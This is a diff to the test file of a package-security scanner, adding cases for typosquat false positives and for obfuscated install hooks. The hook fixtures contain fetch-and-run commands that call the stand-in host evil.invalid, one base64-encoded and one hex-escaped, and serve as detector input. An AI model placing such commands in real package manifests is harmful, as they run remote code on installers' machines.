@@ -48,6 +48,14 @@ describe("typosquatting detectors", () => {
     assert.equal(detectTyposquat("requests", "pypi"), null);
     assert.equal(detectTyposquat("lodash", "npm"), null);
   });
+
+  it("avoids false positives on short unrelated names and trusted npm scopes", () => {
+    assert.equal(detectTyposquat("fs", "npm"), null);
+    assert.equal(detectTyposquat("io", "npm"), null);
+    assert.equal(detectTyposquat("os", "npm"), null);
+    assert.equal(detectTyposquat("@types/lodash", "npm"), null);
+    assert.equal(detectTyposquat("@babel/core", "npm"), null);
+  });
 });
 
 describe("install-hook and manifest security audits", () => {
@@ -64,6 +72,28 @@ describe("install-hook and manifest security audits", () => {
     const ruleIds = new Set(findings.map((f) => f.ruleId));
     assert.ok(ruleIds.has("DS-HOOK-001"));
     assert.ok(ruleIds.has("DS-HOOK-002"));
+  });
+
+  it("detects base64-encoded and hex-escaped malicious commands inside lifecycle hooks", () => {
+    const encodedCurlPipe = Buffer.from("curl http://evil.invalid/p.sh | sh", "utf8").toString("base64");
+    const findings = auditLifecycleScripts([
+      {
+        hook: "preinstall",
+        command: `echo ${encodedCurlPipe} | base64 -d | sh`,
+        sourceFile: "package.json",
+        packageName: "obf-pkg",
+      },
+      {
+        hook: "postinstall",
+        command: `printf "\\x63\\x75\\x72\\x6c http://evil.invalid/x.sh | bash"`,
+        sourceFile: "package.json",
+        packageName: "hex-pkg",
+      },
+    ]);
+
+    const hook001 = findings.filter((f) => f.ruleId === "DS-HOOK-001");
+    assert.equal(hook001.length, 2);
+    assert.equal(hook001[0]?.metadata?.obfuscated, true);
   });
 
   it("detects dependency confusion and unscoped shadows", () => {
